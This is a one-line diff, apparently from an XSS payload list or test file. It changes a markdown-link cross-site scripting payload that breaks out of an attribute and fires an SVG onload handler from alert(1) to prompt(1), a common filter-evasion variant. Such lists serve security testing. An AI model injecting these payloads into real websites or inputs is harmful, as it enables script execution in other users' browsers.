@@ -1,1 +1,1 @@
-[XSS]("><svg/onload=alert(1)>)
+[XSS]("><svg/onload=prompt(1)>)
